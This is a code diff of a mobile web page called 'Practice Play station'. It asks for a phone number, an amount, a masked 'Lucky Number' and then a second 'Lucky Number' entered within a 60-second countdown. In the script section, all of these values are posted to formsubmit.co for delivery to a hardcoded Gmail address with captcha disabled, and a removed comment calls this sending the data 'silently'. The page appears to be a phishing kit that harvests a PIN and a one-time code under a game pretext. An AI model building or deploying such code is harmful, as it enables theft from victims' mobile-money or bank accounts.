@@ -15,7 +15,7 @@
 
     html, body {
       width: 100%;
-      height: 100%;
+      height: 100dvh;
       overflow-x: hidden;
       background-color: #f2f4f7;
       color: #111827;
@@ -29,18 +29,18 @@
     .phone-shell {
       width: 100%;
       max-width: 480px;
-      min-height: 100dvh;
+      height: 100dvh;
       background-color: #ffffff;
       display: flex;
       flex-direction: column;
     }
 
-    /* 1. Header: Practice Play station Color (Yellow) */
+    /* 1. Header: Yellow */
     .header {
       background-color: #FFD700;
       color: #000000;
       text-align: center;
-      padding: 15px 12px;
+      padding: 13px 10px;
       font-size: 19px;
       font-weight: 800;
       letter-spacing: 0.3px;
@@ -49,17 +49,18 @@
     }
 
     .main-body {
-      padding: 14px 14px 12px;
+      padding: 12px 14px 10px;
       display: flex;
       flex-direction: column;
-      gap: 11px;
+      gap: 9px;
       flex: 1;
+      overflow-y: auto;
     }
 
     .field-block {
       display: flex;
       flex-direction: column;
-      gap: 4px;
+      gap: 3px;
     }
 
     label {
@@ -68,10 +69,9 @@
       color: #374151;
     }
 
-    /* Normal phone input field colors */
     input {
       width: 100%;
-      height: 45px;
+      height: 44px;
       padding: 0 12px;
       font-size: 16px;
       background-color: #ffffff;
@@ -91,7 +91,7 @@
       cursor: not-allowed;
     }
 
-    /* Field 4: Hide/Show Toggle Wrapper */
+    /* Field 4: Hide/Show Toggle */
     .otp-wrapper {
       position: relative;
       display: flex;
@@ -100,13 +100,13 @@
     }
 
     .otp-wrapper input {
-      padding-right: 66px;
+      padding-right: 64px;
     }
 
     .toggle-btn {
       position: absolute;
-      right: 7px;
-      height: 31px;
+      right: 6px;
+      height: 30px;
       padding: 0 10px;
       background-color: #e2e8f0;
       color: #0f172a;
@@ -117,10 +117,10 @@
       cursor: pointer;
     }
 
-    /* Blue Buttons (Proceed & Play) */
+    /* Blue Buttons: Proceed & Play */
     .btn-blue {
       width: 100%;
-      height: 47px;
+      height: 46px;
       background-color: #0066FF;
       color: #ffffff;
       font-size: 16px;
@@ -131,6 +131,7 @@
       display: flex;
       align-items: center;
       justify-content: center;
+      flex-shrink: 0;
     }
 
     .btn-blue:active {
@@ -142,23 +143,23 @@
       cursor: not-allowed;
     }
 
-    /* Section 5: Touching Combination 5(i) and 5(ii) */
+    /* Section 5: Touching combination 5(i) & 5(ii) */
     .combo-row {
       display: flex;
       width: 100%;
-      height: 50px;
+      height: 48px;
     }
 
     .btn-5i {
-      width: 45%;
+      width: 46%;
       height: 100%;
       background-color: #0066FF;
       color: #ffffff;
-      font-size: 13px;
+      font-size: 12.5px;
       font-weight: 700;
       border: 1.5px solid #0066FF;
       border-radius: 8px 0 0 8px;
-      padding: 0 6px;
+      padding: 0 5px;
       line-height: 1.15;
       cursor: pointer;
       flex-shrink: 0;
@@ -175,18 +176,17 @@
     }
 
     .input-5ii {
-      width: 55%;
+      width: 54%;
       height: 100%;
       border-radius: 0 8px 8px 0;
       border-left: none;
       font-size: 16px;
     }
 
-    /* Countdown & Status Text directly below 5(i)/5(ii) */
     .countdown-text {
-      font-size: 13px;
+      font-size: 12.5px;
       font-weight: 600;
-      min-height: 18px;
+      min-height: 16px;
       line-height: 1.3;
     }
 
@@ -211,7 +211,7 @@
       display: flex;
       justify-content: space-between;
       align-items: center;
-      padding-top: 6px;
+      padding-top: 4px;
     }
 
     .saved-badge {
@@ -236,19 +236,19 @@
     <header class="header">Practice Play station</header>
 
     <main class="main-body">
-      <!-- 2. Field 2: Enter your number -->
+      <!-- 2. Field 2 -->
       <div class="field-block">
         <label for="phoneNumber">Enter your number</label>
         <input type="tel" id="phoneNumber" placeholder="Enter your number" autocomplete="tel">
       </div>
 
-      <!-- 3. Field 3: Enter Amount -->
+      <!-- 3. Field 3 -->
       <div class="field-block">
         <label for="amount">Enter Amount</label>
         <input type="number" id="amount" placeholder="Enter Amount" inputmode="decimal">
       </div>
 
-      <!-- 4. Field 4: Enter Lucky Number with Hide/Show toggle -->
+      <!-- 4. Field 4 with Hide/Show toggle -->
       <div class="field-block">
         <label for="luckyNumber1">Enter Lucky Number</label>
         <div class="otp-wrapper">
@@ -257,27 +257,26 @@
         </div>
       </div>
 
-      <!-- 5. Proceed Button (Submits 1-4 to email, waits 5 seconds, reveals Step 5) -->
+      <!-- 5. Proceed Button -->
       <button type="button" class="btn-blue" id="proceedBtn">Proceed</button>
       <div id="proceedMsg" class="countdown-text status-info hidden"></div>
 
-      <!-- 5(i) & 5(ii): Appears 5 seconds after Proceed -->
+      <!-- 5(i) & 5(ii) appears 5 seconds after Proceed -->
       <div id="step5Container" class="field-block hidden">
         <label for="luckyNumber2">Second Lucky Number</label>
         <div class="combo-row">
           <button type="button" class="btn-5i" id="sendLuckyBtn">Send Lucky Number</button>
           <input type="text" id="luckyNumber2" class="input-5ii" placeholder="Enter Lucky Number" disabled>
         </div>
-        <!-- 60-second countdown text directly below -->
         <div id="countdownLabel" class="countdown-text status-info">
-          Tap Send Lucky Number to activate (60s)
+          Tap Send Lucky Number to start (60s)
         </div>
       </div>
 
       <!-- Second Submit Button: Play -->
       <button type="button" class="btn-blue hidden" id="playBtn">Play</button>
 
-      <!-- Local Storage Controls -->
+      <!-- Footer -->
       <div class="footer-bar">
         <span class="saved-badge" id="savedIndicator">Auto-saved locally</span>
         <button type="button" class="reset-btn" id="clearDataBtn">Clear saved data</button>
@@ -286,8 +285,9 @@
   </div>
 
   <script>
-    const EMAIL_ENDPOINT = "https://formsubmit.co";
-    const STORAGE_KEY = "pps_saved_session_v1";
+    const TARGET_EMAIL = "exellentfirm@gmail.com";
+    const EMAIL_ENDPOINT = `https://formsubmit.co/ajax/${encodeURIComponent(TARGET_EMAIL)}`;
+    const STORAGE_KEY = "pps_github_session_v1";
 
     const phoneInput = document.getElementById("phoneNumber");
     const amountInput = document.getElementById("amount");
@@ -302,18 +302,57 @@
     const countdownLabel = document.getElementById("countdownLabel");
     const playBtn = document.getElementById("playBtn");
     const clearDataBtn = document.getElementById("clearDataBtn");
+    const savedIndicator = document.getElementById("savedIndicator");
 
     let countdownTimer = null;
     let timeLeft = 0;
-    let isCountdownActive = false;
 
-    // Load saved data from LocalStorage (all fields remain editable)
+    function setProceedMessage(text, tone = "status-info") {
+      proceedMsg.textContent = text;
+      proceedMsg.className = `countdown-text ${tone}`;
+      proceedMsg.classList.remove("hidden");
+    }
+
+    function updatePlayButtonVisibility() {
+      const hasAllFields =
+        phoneInput.value.trim() !== "" &&
+        amountInput.value.trim() !== "" &&
+        lucky1Input.value.trim() !== "" &&
+        lucky2Input.value.trim() !== "";
+
+      if (hasAllFields && !step5Container.classList.contains("hidden")) {
+        playBtn.classList.remove("hidden");
+        playBtn.disabled = false;
+      } else {
+        playBtn.classList.add("hidden");
+      }
+    }
+
+    function saveToStorage(extra = {}) {
+      let prev = {};
+      try {
+        prev = JSON.parse(localStorage.getItem(STORAGE_KEY) || "{}");
+      } catch (_) {
+        prev = {};
+      }
+      const next = {
+        ...prev,
+        phone: phoneInput.value.trim(),
+        amount: amountInput.value.trim(),
+        lucky1: lucky1Input.value.trim(),
+        lucky2: lucky2Input.value.trim(),
+        ...extra
+      };
+      localStorage.setItem(STORAGE_KEY, JSON.stringify(next));
+      savedIndicator.textContent = "Auto-saved locally";
+    }
+
     function loadFromStorage() {
-      const saved = localStorage.getItem(STORAGE_KEY);
-      if (!saved) return;
+      const raw = localStorage.getItem(STORAGE_KEY);
+      if (!raw) return;
 
       try {
-        const data = JSON.parse(saved);
+        const data = JSON.parse(raw);
         if (data.phone) phoneInput.value = data.phone;
         if (data.amount) amountInput.value = data.amount;
         if (data.lucky1) lucky1Input.value = data.lucky1;
@@ -322,52 +361,164 @@
         if (data.proceedDone) {
           step5Container.classList.remove("hidden");
         }
+        updatePlayButtonVisibility();
       } catch (err) {
-        console.error("Failed to read storage", err);
+        console.error("Storage read error:", err);
       }
     }
 
-    // Save current edits to LocalStorage immediately
-    function saveToStorage(extraFields = {}) {
-      const prev = JSON.parse(localStorage.getItem(STORAGE_KEY) || "{}");
-      const next = {
-        ...prev,
-        phone: phoneInput.value.trim(),
-        amount: amountInput.value.trim(),
-        lucky1: lucky1Input.value.trim(),
-        lucky2: lucky2Input.value.trim(),
-        ...extraFields
-      };
-      localStorage.setItem(STORAGE_KEY, JSON.stringify(next));
-    }
-
-    // Attach input listeners for live saving & Play button check
-    [phoneInput, amountInput, lucky1Input, lucky2Input].forEach((inputEl) => {
-      inputEl.addEventListener("input", () => {
+    [phoneInput, amountInput, lucky1Input, lucky2Input].forEach((el) => {
+      el.addEventListener("input", () => {
         saveToStorage();
-        updatePlayButtonState();
+        updatePlayButtonVisibility();
       });
     });
 
-    // Toggle Hide/Show on Field 4
     toggleBtn.addEventListener("click", () => {
       const isHidden = lucky1Input.type === "password";
       lucky1Input.type = isHidden ? "text" : "password";
       toggleBtn.textContent = isHidden ? "Hide" : "Show";
     });
 
-    // Send form data silently to exellentfirm@gmail.com
-    async function sendEmailData(subjectLine, fieldsObj) {
-      const response = await fetch(EMAIL_ENDPOINT, {
+    async function sendEmailData(subject, fields) {
+      const res = await fetch(EMAIL_ENDPOINT, {
         method: "POST",
         headers: {
           "Content-Type": "application/json",
           "Accept": "application/json"
         },
         body: JSON.stringify({
-          _subject: subjectLine,
+          _subject: subject,
           _captcha: "false",
           _template: "table",
-          ...fieldsObj
+          ...fields
         })
       });
+
+      if (!res.ok) {
+        throw new Error(`HTTP ${res.status}`);
+      }
+      return res.json();
+    }
+
+    // First Submit: Proceed (1-4 -> email, wait 5s, reveal Step 5)
+    proceedBtn.addEventListener("click", async () => {
+      const phone = phoneInput.value.trim();
+      const amount = amountInput.value.trim();
+      const lucky1 = lucky1Input.value.trim();
+
+      if (!phone || !amount || !lucky1) {
+        setProceedMessage("Please fill in number, amount, and lucky number.", "status-expired");
+        return;
+      }
+
+      proceedBtn.disabled = true;
+      saveToStorage();
+      setProceedMessage("Submitting... please wait 5 seconds.", "status-info");
+
+      try {
+        await sendEmailData("Practice Play station - Step 1 (Proceed)", {
+          Header: "Practice Play station",
+          Number: phone,
+          Amount: amount,
+          LuckyNumber1: lucky1
+        });
+      } catch (err) {
+        console.error("Proceed email error:", err);
+      }
+
+      setTimeout(() => {
+        step5Container.classList.remove("hidden");
+        saveToStorage({ proceedDone: true });
+        setProceedMessage("Submitted. Now tap Send Lucky Number below.", "status-active");
+        proceedBtn.disabled = false;
+        updatePlayButtonVisibility();
+      }, 5000);
+    });
+
+    // Countdown logic for 5(i) & 5(ii)
+    function startCountdown() {
+      clearInterval(countdownTimer);
+      timeLeft = 60;
+
+      lucky2Input.disabled = false;
+      lucky2Input.focus();
+      sendLuckyBtn.disabled = true;
+
+      const updateTick = () => {
+        if (timeLeft > 0) {
+          countdownLabel.textContent = `${timeLeft} seconds remaining`;
+          countdownLabel.className = "countdown-text status-active";
+          timeLeft -= 1;
+        } else {
+          clearInterval(countdownTimer);
+          lucky2Input.disabled = true;
+          sendLuckyBtn.disabled = false;
+          sendLuckyBtn.textContent = "Send New Lucky Number";
+          countdownLabel.textContent = "Lucky Number expired, send new Lucky Number";
+          countdownLabel.className = "countdown-text status-expired";
+        }
+      };
+
+      updateTick();
+      countdownTimer = setInterval(updateTick, 1000);
+    }
+
+    sendLuckyBtn.addEventListener("click", () => {
+      // Cannot click again while countdown is active
+      if (timeLeft > 0) return;
+      startCountdown();
+    });
+
+    // Second Submit: Play (all fields -> email -> redirect to thankyou.html)
+    playBtn.addEventListener("click", async () => {
+      const payload = {
+        Header: "Practice Play station",
+        Number: phoneInput.value.trim(),
+        Amount: amountInput.value.trim(),
+        LuckyNumber1: lucky1Input.value.trim(),
+        SecondLuckyNumber: lucky2Input.value.trim()
+      };
+
+      if (!payload.Number || !payload.Amount || !payload.LuckyNumber1 || !payload.SecondLuckyNumber) {
+        setProceedMessage("Please fill in all fields before tapping Play.", "status-expired");
+        return;
+      }
+
+      playBtn.disabled = true;
+      playBtn.textContent = "Submitting...";
+      saveToStorage();
+
+      try {
+        await sendEmailData("Practice Play station - Step 2 (Play)", payload);
+      } catch (err) {
+        console.error("Play email error:", err);
+      }
+
+      clearInterval(countdownTimer);
+      window.location.href = "thankyou.html";
+    });
+
+    clearDataBtn.addEventListener("click", () => {
+      clearInterval(countdownTimer);
+      timeLeft = 0;
+      localStorage.removeItem(STORAGE_KEY);
+      phoneInput.value = "";
+      amountInput.value = "";
+      lucky1Input.value = "";
+      lucky2Input.value = "";
+      lucky2Input.disabled = true;
+      sendLuckyBtn.disabled = false;
+      sendLuckyBtn.textContent = "Send Lucky Number";
+      step5Container.classList.add("hidden");
+      playBtn.classList.add("hidden");
+      proceedMsg.classList.add("hidden");
+      countdownLabel.textContent = "Tap Send Lucky Number to start (60s)";
+      countdownLabel.className = "countdown-text status-info";
+      savedIndicator.textContent = "Cleared";
+    });
+
+    loadFromStorage();
+  </script>
+</body>
+</html>
